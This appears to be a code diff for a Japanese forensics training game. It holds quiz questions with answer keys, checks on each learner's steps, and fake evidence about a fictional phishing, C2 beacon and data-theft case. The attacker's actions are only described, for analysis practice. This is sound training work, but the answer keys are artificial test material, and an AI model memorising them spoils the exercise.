+       {id:'bq2',q:'外部から最初にメールを渡したサーバーの IP アドレスは?',a:['198.51.100.23'],ok:'正解。一番下の Received ヘッダーが外部との境界です。SPF は fail、DKIM 署名はなく、DMARC も fail でした。'}],
+ attach:[{id:'bq3',q:'ZIP 内の実行ファイルの SHA-256 の先頭8文字は?',a:[],ok:'正解。ディスクイメージ内の SVCHOS~1.EXE(svchost_upd.exe の短い名前)とも一致しました。このハッシュ値は IOC として、他端末のスイープや脅威情報との照合に使います。'},
+         {id:'bq4',q:'検体の文字列から見つかった通信先のドメインは?',a:['UPDATE-CDN-SYNC.EXAMPLE'],ok:'正解。gate.php への POST、独自の User-Agent「SyncAgent/2.1」、interval=60 といった手がかりも見つかります。'}],
+ exec:[{id:'bq5',q:'2026-11-19 に検体が最初に実行された時刻は日本時間で何時何分?(HH:MM)',a:['10:39'],ok:'正解。Sysmon の時刻は UTC(11/19 01:39:12)なので、+9時間で 10:39。メール受信(10:31)の8分後、親プロセスは explorer.exe(利用者のダブルクリック)でした。持ち出しの前日です。'},
+       {id:'bq6',q:'永続化のために登録されたレジストリの値の名前は?',a:['ONEDRIVESYNC'],ok:'正解。正規のソフトに似せた名前で Run キーに登録し、ログオンのたびに svchost_upd.exe が起動するようにしていました。'}],
+ c2:[{id:'bq7',q:'C2 サーバーの IP アドレスは?',a:['203.0.113.45'],ok:'正解。'},
+     {id:'bq8',q:'ビーコン(定期通信)の間隔は何秒?',a:['60','60秒','60S'],ok:'正解。60秒ごとに POST /gate.php が送られていました。検体の文字列 interval=60 とも一致します。'}],
+ memory:[{id:'mq1',q:'メモリ取得時点で外部の IP アドレスと ESTABLISHED だったプロセスのうち、実行ファイルの場所が不審なプロセスの PID は?',a:['6612'],ok:'正解。PID 6612 の svchost_upd.exe は C:\\Users\\sato\\AppData\\Roaming\\Microsoft から起動され、203.0.113.45:80 と通信していました。OneDrive.exe(PID 5560)の通信先も外部ですが、実行場所は正規のインストール先です。'},
+          {id:'mq2',q:'そのプロセスの親プロセスの名前は?',a:['EXPLORER.EXE','EXPLORER'],ok:'正解。本物の svchost.exe の親は services.exe です。explorer.exe の子として起動しているのは、ログオン時の自動実行(Run キーなど)や利用者の操作で起動されたことを示します。'}],
+ memart:[{id:'ma1',q:'robocopy で USB メモリへコピーされたファイルの数は?',a:['14','14個','14ファイル','14件'],ok:'正解。aurora_spec.pdf だけでなく、AURORA フォルダ全体(3 ディレクトリ、14 ファイル、約 38 MB)が E:\\AURORA にコピーされていました。イベントログは抜粋だったため、メモリで初めて全体像が分かりました。'},
+          {id:'ma2',q:'シェルバッグによると、AURORA 以外に sato が開いていた fs01 上のプロジェクトフォルダの名前は?',a:['KESTREL','\\\\FS01\\PROJECTS\\KESTREL'],ok:'正解。22:04 に別プロジェクト KESTREL の design フォルダも開いていました。コピーの痕跡は見つかっていませんが、影響範囲として fs01 側のアクセスログを確認する必要があります。'},
+          {id:'ma3',q:'Amcache に記録された svchost_upd.exe の SHA-1 の先頭8文字は?',a:[],ok:'正解。ディスクイメージ内の SVCHOS~1.EXE(icat evidence_A.img 5 | sha1sum)とも一致します。Amcache は「どの実行ファイルがいつ実行されたか」をハッシュ値付きで示す、実行の有力な痕跡です。'}],
+ steg:[{id:'sq2',q:'IEND の後ろに追加されていた文字列にある、共有リンクの ID は?',a:['7F3K9Q','HTTPS://DROPVAULT.EXAMPLE/SHARE/7F3K9Q'],ok:'正解。ブラウザ履歴で見つけた共有リンク(22:13 作成)と同じです。有効期限 11/27 も書かれていました。'},
+        {id:'sq3',q:'メタデータ(tEXt チャンク)に Base64 で隠されていたパスワードは?',a:['KX7#AURORA-1120','PASS:KX7#AURORA-1120'],ok:'正解。共有リンクとパスワードを別々の画像に分けて隠していました。'},
+        {id:'sq4',q:'LSB に埋め込まれていた「次の標的」のプロジェクト名は?',a:['KESTREL','KESTREL/DESIGN'],ok:'正解。シェルバッグで見つけた KESTREL フォルダの閲覧(22:04)は、次の持ち出しの下見だった可能性があります。'},
+        {id:'sq5',q:'ADS に隠されていた外部の連絡先のメールアドレスは?',a:['BROKER77@MAIL.EXAMPLE'],ok:'正解。mitre_logo_4.png の本体は本物(mitre_logo_2.png)とハッシュ値まで同じですが、note.txt というストリームが追加されていました。'},
+        {id:'sq1',q:'5つのうち、何も隠されていない本物の画像のファイル名は?',a:['MITRE_LOGO_2.PNG','MITRE_LOGO_2','2'],ok:'正解。mitre_logo_2.png だけが、末尾追加・メタデータ・LSB・ADS(Zone.Identifier 以外)のどれも持っていません。mitre_logo_4.png はハッシュ値が同じでも ADS があるため本物とは言えません。'}],
+ lotl:[{id:'lq1',q:'ping スイープの対象になったネットワークの範囲は?(例: 192.168.1.0/24)',a:['10.20.0.0/24','10.20.0.1-254','10.20.0.1-10.20.0.254','10.20.0.*','10.20.0.X','10.20.0'],ok:'正解。for /L で 10.20.0.1〜254 に1回ずつ ping し、応答(TTL=)だけを表示していました。arp -a、nltest /dclist、net view とあわせて、社内の端末、ドメインコントローラー、共有フォルダを探していました。'},
+        {id:'lq2',q:'集めたファイルの圧縮に使われた Windows 標準のコマンドは?',a:['TAR','TAR.EXE'],ok:'正解。Windows 10(1803 以降)には tar.exe が標準で入っており、-a を付けると拡張子から ZIP 形式が選ばれます。37 ファイル(約 419 MB)を upd.zip(約 391 MB)にまとめていました。'},
+        {id:'lq3',q:'最後のアップロード試行で返ってきた HTTP ステータスコードは?',a:['413'],ok:'正解。413 Request Entity Too Large です。プロキシの送信サイズ上限で拒否されました。その前の bitsadmin も、サーバーが BITS のアップロードに対応しておらず失敗しています。持ち出しは失敗し、upd.zip は C:\\ProgramData\\Microsoft\\Crypto に残っていました。'}],
+ acquire:[{id:'q0b',q:'イメージ取得の対象(原本ディスク)のデバイス名は?(例: /dev/sdz)',a:['/DEV/SDB','SDB'],ok:'正解。/dev/sda は解析用PC自身のシステムディスク、/dev/sdc は証拠保存用ドライブ(/case)です。サイズ、RO(読み取り専用)フラグ、dmesg の接続ログで見分けます。'},
+          {id:'q0a',q:'取得したイメージの SHA-256 の先頭8文字は?',a:[],ok:'正解。原本(/dev/sdb)とイメージのハッシュ値が一致したので、イメージは原本と同一だと示せます。この値が以降の証拠保全記録の基準になります。'}],
+ hash:[{id:'q1',q:'改ざんされておらず、以降の解析に使うべきコピーはどちら?(A または B)',a:['A','コピーA','EVIDENCE_A.IMG'],ok:'正解。記録された SHA-256 と一致するのはコピーA。コピーBは1バイト(MEMO.TXT 内の「3B」→「8B」)が書き換えられています。'}],
+ files:[{id:'q2',q:'HOLIDAY.JPG の実際のファイル形式は?(例: PNG)',a:['PDF'],ok:'正解。先頭が 25 50 44 46 2D(%PDF-)で、中身は AURORA の設計仕様書。拡張子を偽装していました。更新日時 11/02 は元ファイルから引き継がれ、作成日時 22:09 がこのPCにコピーされた時刻です。'}],
+ deleted:[{id:'q3',q:'削除されたファイルに書かれた USB メモリのシリアル番号は?',a:['60A44C413E2B'],ok:'正解。削除されてもデータ本体は残っていました。このシリアルをイベントログで検索すると裏付けが取れます。'}],
+ carving:[{id:'q4',q:'カービングで復元した画像に書かれている図面のリビジョン番号は?(数字のみ)',a:['3','REV3','REV.3'],ok:'正解。ファイルシステム上にエントリが残っていない画像も、シグネチャから復元できました。'}],
+ timeline:[{id:'q5',q:'USB メモリが接続された時刻は日本時間で何時何分?(HH:MM)',a:['22:05'],ok:'正解。ログの記録は UTC(13:05)。日本時間は +9 時間で 22:05。タイムゾーンの取り違えは実務で最も多いミスの一つです。'}],
+ browser:[{id:'q6',q:'ファイルのアップロードに使われたサービスのドメインは?',a:['DROPVAULT.EXAMPLE'],ok:'正解。'},
+          {id:'q7',q:'共有リンクが作成された時刻は日本時間で何時何分?(HH:MM)',a:['22:13'],ok:'正解。WebKit時刻を変換すると 2026-11-20 22:13:30 JST。'}],
+};
+const ALLQ=Object.values(QS).flat();
+const ix=n=>pth(n);
+const used=(e,n,f)=>e.some(x=>x.name===n&&(!f||f(x)));
+const anyArg=(x,re)=>x.args.some(a=>re.test(a));
+const outS=x=>x.out==null?'':typeof x.out==='string'?x.out:dec.decode(x.out.slice(0,20000));
+const userFile=pred=>Object.values(VFS).some(f=>!f.orig&&pred(f.d));
+const STEPS={
+ mail:[
+  {id:'bm1',l:'収集した証拠がハッシュ一覧と一致するか検証する',ex:'sha256sum -c manifest.sha256',t:e=>used(e,'sha256sum',x=>x.args.includes('-c')&&/: OK/.test(outS(x)))},
+  {id:'bm2',l:'メールヘッダーの送信経路と認証結果を読む',ex:'head -n 20 invoice.eml',t:e=>e.some(x=>/Authentication-Results/.test(outS(x))&&/spf=fail/.test(outS(x)))},
+  {id:'bm3',l:'MIME パート(本文と添付)の構成を一覧する',ex:'emldump.py invoice.eml',t:e=>e.some(x=>/^emldump/.test(x.name)&&/application\/zip/.test(outS(x)))}],
+ attach:[
+  {id:'bx1',l:'添付の ZIP をデコードしてファイルに保存する',ex:'emldump.py -s 3 -d invoice.eml > attach.zip',t:()=>userFile(d=>d[0]===0x50&&d[1]===0x4B&&d[2]===3)},
+  {id:'bx2',l:'ZIP の中身を確認して展開する',ex:'unzip attach.zip',t:()=>userFile(d=>d[0]===0x4D&&d[1]===0x5A)},
+  {id:'bx3',l:'形式とハッシュ値を確認する(IOC として記録)',ex:'sha256sum Seikyusho_202611.pdf.exe',t:e=>used(e,'sha256sum',x=>!!SAMPLE_H&&outS(x).includes(SAMPLE_H))},
+  {id:'bx5',l:'ディスクイメージ内の SVCHOS~1.EXE と同じファイルか確かめる',ex:'icat evidence_A.img 5 | sha256sum',t:e=>used(e,'icat',x=>x.args.includes('5'))&&used(e,'sha256sum',x=>!!SAMPLE_H&&outS(x).includes(SAMPLE_H))},
+  {id:'bx4',l:'文字列を抽出して通信先などの手がかりを探す',ex:'strings -n 8 Seikyusho_202611.pdf.exe | grep -i http',t:e=>used(e,'strings')&&e.some(x=>/update-cdn-sync\.example/.test(outS(x)))}],
+ exec:[
+  {id:'be1',l:'プロセス生成(ID 1)を抽出し、親子関係をたどる',ex:'grep "Process Create" sysmon.csv',t:e=>used(e,'grep',x=>/Process Create/.test(outS(x))&&/pdf\.exe/.test(outS(x)))},
+  {id:'be2',l:'エンコードされた PowerShell コマンドを復号する',ex:'grep -o "enc [A-Za-z0-9+/=]*" sysmon.csv | head -n 1 | cut -d" " -f2 | base64 -d | iconv -f UTF-16LE -t UTF-8',t:e=>used(e,'iconv',x=>/Set-ItemProperty/.test(outS(x)))},
+  {id:'be3',l:'レジストリ変更(ID 13)から永続化の設定を確認する',ex:'grep "Registry value set" sysmon.csv',t:e=>used(e,'grep',x=>/CurrentVersion\\Run\\OneDriveSync/.test(outS(x)))}],
+ c2:[
+  {id:'bn1',l:'DNS ログで検体のドメインの名前解決を確認する',ex:'grep update-cdn-sync dns.log',t:e=>used(e,'grep',x=>/update-cdn-sync[^\n]*203\.0\.113\.45/.test(outS(x)))},
+  {id:'bn2',l:'宛先 IP ごとの接続回数を集計する',ex:'grep -v "^#" conn.log | cut -f5 | sort | uniq -c | sort -rn | head',t:e=>used(e,'uniq',x=>/\d+ 203\.0\.113\.45/.test(outS(x)))},
+  {id:'bn3',l:'C2 への接続時刻を並べて間隔を調べる',ex:'grep 203.0.113.45 conn.log | cut -f1 | head -n 5',t:e=>used(e,'grep',x=>x.args.includes('203.0.113.45'))&&used(e,'cut',x=>/^17\d{8}\.\d+$/m.test(outS(x)))},
+  {id:'bn4',l:'HTTP ログで URI と User-Agent を確認する',ex:'grep 203.0.113.45 http.log | head -n 3',t:e=>e.some(x=>/gate\.php/.test(outS(x))&&/SyncAgent/.test(outS(x)))}],
+ memory:[
+  {id:'m1',l:'メモリイメージの OS 情報と取得時刻を確認する',ex:'vol -f memory.raw windows.info',t:e=>e.some(x=>x.plug==='info'&&/SystemTime|Image date and time/.test(outS(x)))},
+  {id:'m2',l:'プロセスの親子関係を一覧する',ex:'vol -f memory.raw windows.pstree',t:e=>e.some(x=>['pstree','pslist','psscan'].includes(x.plug)&&/svchost_upd/.test(outS(x)))},
+  {id:'m3',l:'ネットワーク接続と、その通信元プロセスを一覧する',ex:'vol -f memory.raw windows.netscan',t:e=>e.some(x=>['netscan','netstat'].includes(x.plug)&&/203\.0\.113\.45/.test(outS(x)))},
+  {id:'m4',l:'気になるプロセスのコマンドライン(実行ファイルのパス)を確認する',ex:'vol -f memory.raw windows.cmdline --pid 6612 5560',t:e=>e.some(x=>x.plug==='cmdline'&&/AppData\\Roaming\\Microsoft\\svchost_upd\.exe/.test(outS(x)))}],
+ memart:[
+  {id:'ma_c',l:'コンソールのコマンド履歴と画面出力を取り出す',ex:'vol -f memory.raw windows.consoles',t:e=>e.some(x=>['consoles','cmdscan'].includes(x.plug)&&/robocopy/i.test(outS(x)))},
+  {id:'ma_s',l:'シェルバッグからフォルダを開いた記録を確認する',ex:'vol2.py -f memory.raw --profile=Win10x64_19041 shellbags',t:e=>e.some(x=>x.plug==='shellbags')},
+  {id:'ma_h',l:'Shimcache(AppCompatCache)に残る実行ファイルを確認する',ex:'vol -f memory.raw windows.shimcachemem',t:e=>e.some(x=>x.plug==='shimcache'&&/svchost_upd/.test(outS(x)))},
+  {id:'ma_a',l:'Amcache から実行ファイルのパスと SHA-1 を確認する',ex:'vol -f memory.raw windows.amcache | grep -i svchost',t:e=>e.some(x=>x.plug==='amcache')}],
+ steg:[
+  {id:'sg1',l:'フォルダ内の画像のサイズとハッシュ値を比べる',ex:'sha256sum Desktop/MITRE/*',t:e=>used(e,'sha256sum',x=>/mitre_logo_1[\s\S]*mitre_logo_5/.test(outS(x)))},
+  {id:'sg2',l:'PNG の構造を検査し、終端(IEND)の後ろのデータを見つける',ex:'pngcheck Desktop/MITRE/*.png',t:e=>e.some(x=>/additional data after IEND|Trailer data after PNG IEND|DV-SHARE/.test(outS(x)))},
+  {id:'sg3',l:'メタデータに隠された文字列を見つけ、Base64 をデコードする',ex:'exiftool -Comment -b Desktop/MITRE/mitre_logo_5.png | base64 -d',t:e=>e.some(x=>/PASS: Kx7/.test(outS(x)))},
+  {id:'sg4',l:'画素の最下位ビット(LSB)に埋め込まれた文字列を検出する',ex:'zsteg Desktop/MITRE/mitre_logo_1.png',t:e=>used(e,'zsteg',x=>/NEXT: KESTREL/.test(outS(x)))},
+  {id:'sg5',l:'代替データストリーム(ADS)を一覧する',ex:'getfattr -n ntfs.streams.list Desktop/MITRE/*.png',t:e=>used(e,'getfattr',x=>/note\.txt/.test(outS(x)))},
+  {id:'sg6',l:'見つけた ADS の中身を読む',ex:"cat 'Desktop/MITRE/mitre_logo_4.png:note.txt'",t:e=>e.some(x=>/broker77/.test(outS(x)))}],
+ lotl:[
+  {id:'bl1',l:'終了済みのプロセスも含め、svchost_upd.exe の配下で動いたプロセスを洗い出す',ex:'vol -f memory.raw windows.psscan',t:e=>e.some(x=>x.plug==='psscan'&&/nltest/.test(outS(x)))},
+  {id:'bl2',l:'遠隔操作されたシェルのコマンド履歴と画面出力を読む',ex:'vol -f memory.raw windows.consoles --pid 7904',t:e=>e.some(x=>['consoles','cmdscan'].includes(x.plug)&&/nltest/.test(outS(x)))},
+  {id:'bl3',l:'メモリ上のファイルオブジェクトから圧縮ファイルを探す',ex:'vol -f memory.raw windows.filescan | grep -i zip',t:e=>e.some(x=>x.plug==='filescan'&&/upd\.zip/.test(outS(x)))}],
+ acquire:[
+  {id:'a1',l:'接続されたディスクを一覧し、証拠ディスクを特定する',ex:'lsblk',t:e=>used(e,'lsblk')||used(e,'fdisk',x=>/\/dev\/sdb/.test(outS(x)))},
+  {id:'a2',l:'書き込み防止(Write Protect)が有効か確認する',ex:'dmesg | grep -i protect',t:e=>used(e,'dmesg',x=>/Write Protect is on/.test(outS(x)))||used(e,'blockdev',x=>x.args.includes('--getro')&&/^1/.test(outS(x)))},
+  {id:'a3',l:'取得前に原本のハッシュ値を計算する',ex:'sha256sum /dev/sdb',t:e=>used(e,'sha256sum',x=>x.args.includes('/dev/sdb')&&!x.err)||used(e,'dc3dd',x=>x.args.includes('if=/dev/sdb')&&/hash=/.test(x.args.join(' ')))},
+  {id:'a4',l:'dd で原本をセクタ単位で複製し、イメージファイルを作る',ex:'dd if=/dev/sdb of=evidence.img bs=512 conv=noerror,sync status=progress',t:()=>userFile(d=>d.length===IMG.length&&d.every((v,i)=>v===IMG[i]))},
+  {id:'a5',l:'イメージのハッシュ値を計算し、原本と一致することを確認する',ex:'sha256sum evidence.img',t:e=>used(e,'sha256sum',x=>x.args.some(a=>VFS[pth(a)]&&!VFS[pth(a)].orig)&&outS(x).includes(hashes.rec))||used(e,'dc3dd',x=>/\[ok\]/.test(outS(x)))}],
+ hash:[
+  {id:'h1',l:'証拠保全記録を表示し、取得時のハッシュ値を確認する',ex:'cat coc.txt',t:e=>used(e,'cat',x=>x.args.some(a=>ix(a)==='coc.txt'))},
+  {id:'h2',l:'コピーA の SHA-256 を計算する',ex:'sha256sum evidence_A.img',t:e=>used(e,'sha256sum',x=>x.args.some(a=>ix(a)==='evidence_A.img'))},
+  {id:'h3',l:'コピーB の SHA-256 を計算して記録と比べる',ex:'sha256sum evidence_B.img',t:e=>used(e,'sha256sum',x=>x.args.some(a=>ix(a)==='evidence_B.img'))}],
+ files:[
+  {id:'f1',l:'ボリュームの構造(セクタサイズ、データ領域)を確認する',ex:'fsstat evidence_A.img',t:e=>used(e,'fsstat',x=>!x.err)},
+  {id:'f2',l:'ファイル一覧とエントリ番号を表示する',ex:'fls evidence_A.img',t:e=>used(e,'fls',x=>!x.err)},
+  {id:'f3',l:'HOLIDAY.JPG のデータを取り出してファイルに保存する',ex:'icat evidence_A.img 4 > holiday.bin',t:()=>userFile(d=>starts(d,'%PDF-1.4'))},
+  {id:'f4',l:'file コマンドで本当の形式を判定する',ex:'file holiday.bin',t:e=>used(e,'file',x=>/PDF document/.test(outS(x)))},
+  {id:'f5',l:'先頭バイト(シグネチャ)を16進で確認する',ex:'xxd -l 32 holiday.bin',t:e=>used(e,'xxd',x=>/2550 4446/.test(outS(x)))}],
+ deleted:[
+  {id:'d1',l:'削除済みのエントリだけを一覧する',ex:'fls -d evidence_A.img',t:e=>used(e,'fls',x=>x.args.includes('-d')&&/\* \d+:/.test(outS(x)))},
+  {id:'d2',l:'削除済みエントリのメタデータ(サイズ・時刻・セクタ)を確認する',ex:'istat evidence_A.img 3',t:e=>used(e,'istat',x=>/Not Allocated/.test(outS(x)))},
+  {id:'d3',l:'削除済みエントリのデータを取り出して中身を読む',ex:'icat evidence_A.img 3',t:e=>used(e,'icat',x=>/60A44C/.test(outS(x)))}],
+ carving:[
+  {id:'c1',l:'ディスク全体から JPEG のシグネチャ FFD8FF を探す',ex:'sigfind -b 512 FFD8FF evidence_A.img',t:e=>used(e,'sigfind',x=>/Block: 10/.test(outS(x)))||used(e,'grep',x=>/^5120:/m.test(outS(x)))},
+  {id:'c2',l:'見つけた位置から JPEG を切り出す(dd または foremost)',ex:'dd if=evidence_A.img of=carved.jpg bs=512 skip=10 count=26',t:()=>userFile(d=>d[0]===0xFF&&d[1]===0xD8&&d[2]===0xFF)},
+  {id:'c3',l:'切り出した画像を開いて確認する',ex:'open carved.jpg',t:e=>used(e,'open',x=>!!x.html)}],
+ timeline:[
+  {id:'t1',l:'ログの列と時刻の書式を確認する',ex:'head -n 5 events.csv',t:e=>used(e,'head',x=>/TimeCreated/.test(outS(x)))},
+  {id:'t2',l:'USB 関連のイベントだけを抽出する',ex:'grep -i usb events.csv',t:e=>used(e,'grep',x=>/DriverFrameworks/.test(outS(x)))},
+  {id:'t3',l:'ログの UTC 時刻を日本時間に変換する',ex:'TZ=Asia/Tokyo date -d "2026-11-20T13:05:12Z"',t:e=>used(e,'date',x=>/JST/.test(outS(x))&&x.args.some(a=>/^-d|--date/.test(a)))}],
+ browser:[
+  {id:'b1',l:'History ファイルの形式を確認する',ex:'file History',t:e=>used(e,'file',x=>/SQLite/.test(outS(x)))},
+  {id:'b2',l:'データベースのテーブル一覧を表示する',ex:'sqlite3 History ".tables"',t:e=>used(e,'sqlite3',x=>/urls/.test(outS(x))&&anyArg(x,/^\.tables/))},
+  {id:'b3',l:'urls テーブルの中身を表示する',ex:'sqlite3 History "SELECT id, url, title, last_visit_time FROM urls"',t:e=>used(e,'sqlite3',x=>/dropvault/.test(outS(x)))},
+  {id:'b4',l:'last_visit_time を日本時間に変換する',ex:`sqlite3 History "SELECT url, datetime(last_visit_time/1000000-11644473600, 'unixepoch', '+9 hours') FROM urls"`,t:e=>used(e,'sqlite3',x=>/2026-11-20 22:1/.test(outS(x)))||used(e,'date',x=>/Nov 20 22:1\d:\d\d JST/.test(outS(x)))}],
+};
+const stepsDone=k=>(STEPS[k]||[]).every(s=>st.steps[s.id]);
+
+/* ========= 状態 ========= */
+let st={solved:{},steps:{},branch:0};
+const LS='fdlab-progress-v1';
+function save(){try{localStorage.setItem(LS,JSON.stringify(st))}catch(e){}}
+let hashes={};
+
+/* ========= 仮想ファイルシステム ========= */
+const VFS={};
+const put=(n,d,orig)=>{VFS[n]={d:typeof d==='string'?enc.encode(d):d,orig:!!orig}};
+const pth=p=>String(p).replace(/^\/case\/?/,'').replace(/^(\.\/)+/,'').replace(/\/+$/,'');
+const getF=p=>{const n=pth(p);if(n==='/dev/sdb')return {d:IMG,orig:true,dev:true};if(n==='/dev/null')return {d:new Uint8Array(0),orig:true,dev:true};if(VFS[n])return VFS[n];const m=n.match(/^(.+?):([^:/]+)$/);if(m&&ADS[m[1]]?.[m[2]])return {d:ADS[m[1]][m[2]],orig:true,ads:1};return undefined};
+const BLOCKED={sda:'/dev/sda は解析用PC自身のシステムディスクです。取り違えに注意!証拠ディスクは lsblk でサイズと RO フラグを見て特定しましょう。',sdc:'/dev/sdc は証拠の保存先ドライブ(/case にマウント済み)です。証拠ディスクではありません。'};
+const NSEC=IMG.length/512,KIB=(IMG.length/1024).toFixed(1);
+const LSBLK=`NAME   MAJ:MIN RM   SIZE RO TYPE MOUNTPOINTS
+sda      8:0    0 238.5G  0 disk
+├─sda1   8:1    0   512M  0 part /boot/efi
+└─sda2   8:2    0   238G  0 part /
+sdb      8:16   0  ${KIB}K  1 disk
+sdc      8:32   0   1.8T  0 disk
+└─sdc1   8:33   0   1.8T  0 part /case
+`;
+const DMESG=`[ 8121.004417] usb 2-1: USB disconnect, device number 3
+[ 8123.402114] usb 2-1: new SuperSpeed USB device number 4 using xhci_hcd
+[ 8123.425530] usb 2-1: New USB device found, idVendor=1e1d, idProduct=0035, bcdDevice= 1.00
+[ 8123.425536] usb 2-1: Product: Forensic Bridge FB-35 (read-only)
+[ 8123.425539] usb 2-1: Manufacturer: Lab Write Blocker
+[ 8123.431002] usb-storage 2-1:1.0: USB Mass Storage device detected
+[ 8123.431310] scsi host3: usb-storage 2-1:1.0
+[ 8124.452771] scsi 3:0:0:0: Direct-Access     TRAINING SATO-PC SSD     1.0  PQ: 0 ANSI: 6
+[ 8124.453410] sd 3:0:0:0: [sdb] ${NSEC} 512-byte logical blocks: (${(IMG.length/1000).toFixed(1)} kB/${KIB} KiB)
+[ 8124.453922] sd 3:0:0:0: [sdb] Write Protect is on
+[ 8124.454107] sd 3:0:0:0: [sdb] Mode Sense: 03 00 80 00
+[ 8124.470215] sd 3:0:0:0: [sdb] Attached SCSI removable disk
+`;
+let ENV={TZ:'UTC',USER:'analyst',HOME:'/case',PWD:'/case'};
+const tzOff=env=>/tokyo|japan|jst/i.test(env.TZ||'')?9:0;
+const tzName=env=>tzOff(env)?'JST':'UTC';
+const README=`ラボの証拠ファイル(/case)
+  coc.txt          証拠保全記録(Chain of Custody)
+  evidence_A.img   ディスクイメージ(作業用コピーA)
+  evidence_B.img   ディスクイメージ(作業用コピーB)
+  events.csv       イベントログ(EVTX を CSV 化したもの。時刻は UTC)
+  History          Chrome の閲覧履歴データベース(SQLite)
+  memory.raw       稼働中の SATO-PC から取得したメモリイメージ(vol / vol2.py / rekal で解析)
+  Desktop/MITRE/   sato のデスクトップにあった MITRE フォルダ(NTFS から読み取り専用で取得)
+  ※ events.csv は監査ログから主要なイベントを抽出したものです(一部のイベントは抜粋)
+  /dev/sdb         ライトブロッカー経由で接続された押収PCのディスク(原本)
+
+証拠ファイルは読み取り専用です。取り出したデータは新しいファイル名で保存してください。
+help でコマンド一覧、hint で次の手順のヒントを表示します。
+`;
+async function initVFS(){
+ hashes.rec=await digest('SHA-256',IMG);QS.acquire[1].a=[hashes.rec.slice(0,8)];
+ put('README.txt',README,1);
+ put('coc.txt',`証拠保全記録 (Chain of Custody)
+------------------------------------------------
+証拠番号   : EV-001
+対象       : SATO-PC ユーザーボリューム
+取得日時   : 2026-11-23 10:14 JST
+取得者     : CSIRT 解析担当(ミッション1で実施)
+取得方法   : ライトブロッカー経由で /dev/sdb を dd により物理イメージ取得
+サイズ     : ${IMG.length} bytes
+SHA-256    : ${hashes.rec}
+備考       : 作業用コピーを2つ作成(evidence_A.img / evidence_B.img)
+             コピーBは別担当者が一時的に持ち出していた
+
+証拠番号   : EV-002
+対象       : SATO-PC 物理メモリ(稼働中、sato のセッションは画面ロック状態)
+取得日時   : 2026-11-21 08:39 JST
+取得者     : CSIRT 初動担当(ir-admin で別セッションにログオンして実施)
+取得方法   : WinPmem(winpmem_mini_x64_rc2.exe)で外付けドライブ D: に取得
+ファイル   : memory.raw(ラボ用に縮小した模擬データ)
+SHA-256    : ${hashes.mem}
+備考       : メモリ取得後に電源を切り、ディスクを押収(EV-001)
+
+証拠番号   : EV-003
+対象       : SATO-PC C: ボリューム(NTFS)の C:\\Users\\sato\\Desktop\\MITRE
+取得日時   : 2026-11-23 11:02 JST
+取得方法   : 押収ディスクの複製を ntfs-3g で読み取り専用マウント
+             (-o ro,streams_interface=windows)し、NTFS の属性を保ったまま確認
+場所       : /case/Desktop/MITRE
+`,1);
+ hashes.mem=await digest('SHA-256',MEMRAW);
+ put('evidence_A.img',IMG,1);put('memory.raw',MEMRAW,1);mkSteg();put('evidence_B.img',COPY_B,1);put('events.csv',EVCSV,1);put('History',HISTDB,1);
+ SAMPLE_H=await digest('SHA-256',SAMPLE);SAMPLE_SHA1=await digest('SHA-1',SAMPLE);QS.memart[2].a=[SAMPLE_SHA1.slice(0,8)];QS.attach[0].a=[SAMPLE_H.slice(0,8)];if(st.branch)await addBranch()}
+
+/* ========= コマンド実装 ========= */
+const R=out=>({out}),E=err=>({err});
+const num=s=>{s=String(s);return /^-?0x[0-9a-f]+$/i.test(s)?parseInt(s,16)*(s[0]==='-'?-1:1):/^-?\d+$/.test(s)?parseInt(s,10):NaN};
+const sz=s=>{const m=String(s).match(/^(\d+)([kKmM]?)$/);return m?+m[1]*({k:1024,K:1024,m:1048576,M:1048576}[m[2]]||1):NaN};
+function inputOf(nm,files,stdin){if(!files.length||files[0]==='-'){if(stdin)return {d:stdin};return {e:`${nm}: 入力がありません(ファイル名を指定してください)`}}
+ const f=getF(files[0]);if(!f)return {e:`${nm}: ${files[0]}: そのようなファイルやディレクトリはありません`};return {d:f.d}}
+function describe(d){if(!d.length)return 'empty';
+ if(starts(d,'FDLAB1'))return 'FDLAB1 training filesystem image (FAT-like), label "SATO-PC-USR", sector size 512, boot signature 0x55AA';
+ const s=sniff(d);
+ if(s){if(s.t==='JPEG')return 'JPEG image data, JFIF standard 1.01';if(s.t==='PDF')return `PDF document, version ${String.fromCharCode(...d.slice(5,8))}`;if(s.t==='PNG'){const p=pngParse(d);return p&&p.w?`PNG image data, ${p.w} x ${p.h}, ${p.bd}-bit/color ${CTN[p.ct]}, ${p.il?'interlaced':'non-interlaced'}`:'PNG image data'};if(s.t.startsWith('SQLite'))return 'SQLite 3.x database, last written using SQLite version 3045000';if(s.t.startsWith('ZIP'))return 'Zip archive data, at least v2.0 to extract, compression method=store';if(s.t.startsWith('Windows 実行'))return 'PE32 executable (GUI) Intel 80386, for MS Windows';if(s.t.startsWith('ELF'))return 'ELF executable';if(s.t==='GZIP')return 'gzip compressed data';return s.t+' data'}
+ if(!isText(d))return 'data';
+ if(/^(Return-Path|Received|From|Delivered-To):/.test(dec.decode(d.slice(0,40))))return 'RFC 822 mail, Unicode text, UTF-8 text';
+ if(starts(d,'#separator'))return 'Zeek log, ASCII text';
+ let na=false;for(let i=0;i<Math.min(d.length,4096);i++)if(d[i]>127){na=true;break}
+ const first=dec.decode(d.slice(0,300)).split('\n')[0];
+ return (first.split(',').length>3?'CSV ':'')+(na?'Unicode text, UTF-8 text':'ASCII text')}
+function textLines(d){const t=dec.decode(d);const l=t.split('\n');if(l.length&&l[l.length-1]==='')l.pop();return l}
+function headTail(nm,a,io){let n=10,c=null;const files=[];
+ for(let i=0;i<a.length;i++){const x=a[i];if(x==='-n')n=num(a[++i]);else if(x==='-c')c=num(a[++i]);else if(/^-n-?\d+$/.test(x))n=num(x.slice(2));else if(/^-\d+$/.test(x))n=num(x.slice(1));else if(/^-c\d+$/.test(x))c=num(x.slice(2));else files.push(x)}
+ if(isNaN(n)||(c!=null&&isNaN(c)))return E(`${nm}: 不正な行数です`);
+ const r=inputOf(nm,files,io.stdin);if(r.e)return E(r.e);
+ if(c!=null)return R(nm==='head'?r.d.slice(0,c):r.d.slice(Math.max(0,r.d.length-c)));
+ const l=textLines(r.d);const s=nm==='head'?l.slice(0,n):l.slice(-n);return R(s.length?s.join('\n')+'\n':'')}
+function xxdFmt(d,s,e,base,c=16){const out=[];for(let o=s;o<e;o+=c){let h='',a='';for(let i=0;i<c;i++){const p=o+i;if(p<e){h+=d[p].toString(16).padStart(2,'0');a+=d[p]>=32&&d[p]<127?String.fromCharCode(d[p]):'.'}else h+='  ';if(i%2)h+=' '}
